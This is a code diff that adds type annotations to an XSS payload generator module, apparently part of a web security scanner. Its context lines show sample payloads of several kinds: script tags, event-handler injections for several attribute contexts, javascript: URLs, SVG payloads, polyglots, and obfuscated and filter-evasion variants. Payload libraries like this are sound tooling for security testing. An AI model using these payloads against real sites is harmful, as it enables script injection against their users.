@@ -5,7 +5,7 @@ Advanced payload generation module with comprehensive XSS payload library.
 import random
 import re
 import string
-from typing import Dict, List, Optional, Sequence, Set, Tuple
+from typing import ClassVar, Dict, List, Optional, Sequence, Set, Tuple
 from dataclasses import dataclass
 from enum import Enum
 
@@ -49,7 +49,7 @@ class PayloadGenerator:
     # ================================================================
     # Basic HTML payloads
     # ================================================================
-    HTML_PAYLOADS = [
+    HTML_PAYLOADS: ClassVar = [
         # --- Original ---
         "<script>{marker}</script>",
         "<img src=x onerror={marker}>",
@@ -257,7 +257,7 @@ class PayloadGenerator:
     # ================================================================
     # Attribute payloads — double-quoted context
     # ================================================================
-    ATTR_DOUBLE_PAYLOADS = [
+    ATTR_DOUBLE_PAYLOADS: ClassVar = [
         # --- Original ---
         "\" onerror={marker} \"",
         "\" onmouseover={marker} \"",
@@ -300,7 +300,7 @@ class PayloadGenerator:
     # ================================================================
     # Attribute payloads — single-quoted context
     # ================================================================
-    ATTR_SINGLE_PAYLOADS = [
+    ATTR_SINGLE_PAYLOADS: ClassVar = [
         # --- Original ---
         "' onerror={marker} '",
         "' onmouseover={marker} '",
@@ -336,7 +336,7 @@ class PayloadGenerator:
     # ================================================================
     # Attribute payloads — unquoted context
     # ================================================================
-    ATTR_UNQUOTED_PAYLOADS = [
+    ATTR_UNQUOTED_PAYLOADS: ClassVar = [
         # --- Original ---
         " onerror={marker} ",
         " onmouseover={marker} ",
@@ -372,7 +372,7 @@ class PayloadGenerator:
     # ================================================================
     # JavaScript payloads
     # ================================================================
-    JS_PAYLOADS = [
+    JS_PAYLOADS: ClassVar = [
         # --- Original ---
         ";{marker}//",
         ");{marker}//",
@@ -428,7 +428,7 @@ class PayloadGenerator:
     # ================================================================
     # CSS payloads
     # ================================================================
-    CSS_PAYLOADS = [
+    CSS_PAYLOADS: ClassVar = [
         # --- Original ---
         ";expression({marker})",
         "};{marker};{",
@@ -473,7 +473,7 @@ class PayloadGenerator:
     # ================================================================
     # URL payloads
     # ================================================================
-    URL_PAYLOADS = [
+    URL_PAYLOADS: ClassVar = [
         # --- Original ---
         "javascript:{marker}",
         "data:text/html,<script>{marker}</script>",
@@ -519,7 +519,7 @@ class PayloadGenerator:
     # ================================================================
     # SVG payloads
     # ================================================================
-    SVG_PAYLOADS = [
+    SVG_PAYLOADS: ClassVar = [
         # --- Original ---
         "<svg onload={marker}>",
         "<svg><script>{marker}</script></svg>",
@@ -554,7 +554,7 @@ class PayloadGenerator:
     # ================================================================
     # Polyglot payloads (work in multiple contexts)
     # ================================================================
-    POLYGLOT_PAYLOADS = [
+    POLYGLOT_PAYLOADS: ClassVar = [
         # --- Original ---
         "<script>/*<sCRIPT%20src=x%20onerror={marker}>*/</script>",
         "<script>/*<script>{marker}</script>*/</script>",
@@ -587,7 +587,7 @@ class PayloadGenerator:
     # ================================================================
     # Obfuscated payloads
     # ================================================================
-    OBFUSCATED_PAYLOADS = [
+    OBFUSCATED_PAYLOADS: ClassVar = [
         # --- Original ---
         "<script>eval(String.fromCharCode(97,108,101,114,116,40,49,41))</script>",
         "<script>alert&#40;1&#41;</script>",
@@ -632,7 +632,7 @@ class PayloadGenerator:
     # ================================================================
     # Filter evasion payloads
     # ================================================================
-    EVASION_PAYLOADS = [
+    EVASION_PAYLOADS: ClassVar = [
         # --- Original ---
         "<script>{marker}</script>",
         "<script >{marker}</script>",
@@ -1937,7 +1937,7 @@ _BLIND_TEMPLATES: Dict[str, List[str]] = {
     ],
 }
 
-_BLIND_CONTEXTS = {
+_BLIND_CONTEXTS: dict[str, PayloadContext] = {
     "html": PayloadContext.HTML,
     "attr_double": PayloadContext.ATTR_DOUBLE,
     "attr_single": PayloadContext.ATTR_SINGLE,
